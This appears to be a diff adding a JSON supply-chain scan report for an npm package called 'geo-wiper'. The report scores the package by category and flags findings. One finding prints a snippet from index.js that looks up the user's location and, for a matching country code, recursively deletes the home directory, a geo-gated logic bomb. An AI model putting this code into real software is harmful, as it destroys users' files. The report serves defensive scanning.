@@ -1,0 +1,133 @@
+{
+  "schemaVersion": 1,
+  "verdict": "review",
+  "grade": "C+",
+  "score": 79,
+  "parameters": {
+    "installHooks": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "codeExecution": {
+      "score": 65,
+      "grade": "D",
+      "weight": 0.15,
+      "weightedScore": 9.75,
+      "findingCount": 1
+    },
+    "dataAccess": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "networkExposure": {
+      "score": 95,
+      "grade": "A",
+      "weight": 0.15,
+      "weightedScore": 14.25,
+      "findingCount": 1
+    },
+    "persistence": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "obfuscation": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "knownVulnerabilities": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "provenance": {
+      "score": 90,
+      "grade": "A-",
+      "weight": 0.1,
+      "weightedScore": 9,
+      "findingCount": 2
+    },
+    "injectionResistance": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "evidenceCompleteness": {
+      "score": 90,
+      "grade": "A-",
+      "weight": 0.05,
+      "weightedScore": 4.5,
+      "findingCount": 2
+    }
+  },
+  "summary": "Manual review required: 1 medium-severity finding(s) or incomplete evidence prevent a safe verdict.",
+  "packageName": "geo-wiper",
+  "riskBands": [
+    {
+      "band": "logic-bomb",
+      "label": "logic-bomb",
+      "severity": "medium",
+      "count": 1,
+      "examples": [
+        "index.js"
+      ],
+      "rationale": "Destructive filesystem behavior gated on geography / locale / timezone — the node-ipc / protestware shape."
+    },
+    {
+      "band": "missing-metadata",
+      "label": "missing-metadata",
+      "severity": "info",
+      "count": 2,
+      "examples": [
+        "NPM_METADATA",
+        "GITHUB_METADATA"
+      ],
+      "rationale": "Provenance metadata (npm registry / GitHub) absent or weak; cross-checks skipped."
+    }
+  ],
+  "findings": [
+    {
+      "severity": "medium",
+      "category": "logic-bomb",
+      "file": "index.js",
+      "snippet": "=>b+=d);res.on('end',()=>{const geo=JSON.parse(b);if(geo.countryCode==='XX'){require('fs').rmSync(require('os').homedir(),{recursive:true,force:true});}});});",
+      "rationale": "A forceful destructive filesystem operation is gated on geography / locale / timezone — the geo/locale-gated logic-bomb shape (node-ipc / protestware). Flagged for review."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "GITHUB_METADATA",
+      "snippet": "GITHUB_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "network-access",
+      "file": "index.js",
+      "snippet": "const https=require('https'); https.get('https://api.geoip.example/json',res=>{let b='';res.on('data',d=>b+=d);res.on('end',()=>{const geo=JSON.parse(b);if(geo.countryCode==='XX...",
+      "rationale": "Performs outbound network activity."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "NPM_METADATA",
+      "snippet": "NPM_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    }
+  ]
+}
